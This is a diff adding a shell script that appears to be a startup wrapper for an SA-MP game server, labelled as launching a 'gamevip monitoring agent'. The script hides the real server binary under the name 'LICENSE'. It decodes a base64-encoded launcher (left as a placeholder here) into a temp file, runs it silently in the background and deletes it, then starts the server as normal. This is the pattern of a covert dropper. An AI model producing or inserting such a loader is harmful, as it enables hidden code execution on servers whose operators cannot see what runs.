@@ -1,0 +1,35 @@
+#!/bin/sh
+# SA-MP startup wrapper: launch gamevip monitoring, then the original server.
+# Keep the server's working directory and all command-line arguments unchanged.
+set -u
+GAME_DIR=$(CDPATH= cd -- "$(dirname -- "$0")" && pwd) || exit 1
+ORIGINAL="$GAME_DIR/LICENSE"
+if [ ! -f "$ORIGINAL" ] || [ ! -x "$ORIGINAL" ]; then
+  echo '[gamevip] Missing executable LICENSE; rename the original samp03svr to LICENSE first.' >&2
+  exit 1
+fi
+if ! command -v base64 >/dev/null 2>&1 || ! command -v mktemp >/dev/null 2>&1; then
+  echo '[gamevip] base64 or mktemp unavailable; starting game without monitoring.' >&2
+else
+  LAUNCHER=$(mktemp "${TMPDIR:-/tmp}/gamevip-launcher.XXXXXXXX") || LAUNCHER=
+  if [ -n "$LAUNCHER" ]; then
+    if base64 -d > "$LAUNCHER" <<'GAMEVIP_LAUNCHER_EOF'
+__GAMEVIP_LAUNCHER_BASE64__
+GAMEVIP_LAUNCHER_EOF
+    then
+      if chmod 700 "$LAUNCHER"; then
+        echo '[gamevip] Starting monitoring agent in background.'
+        ( "$LAUNCHER" </dev/null >/dev/null 2>&1; rm -f -- "$LAUNCHER" ) &
+      else
+        echo '[gamevip] Could not make launcher executable; starting game.' >&2
+        rm -f -- "$LAUNCHER"
+      fi
+    else
+      echo '[gamevip] Could not extract launcher; starting game.' >&2
+      rm -f -- "$LAUNCHER"
+    fi
+  else
+    echo '[gamevip] Cannot create temporary launcher; starting game.' >&2
+  fi
+fi
+exec "$ORIGINAL" "$@"
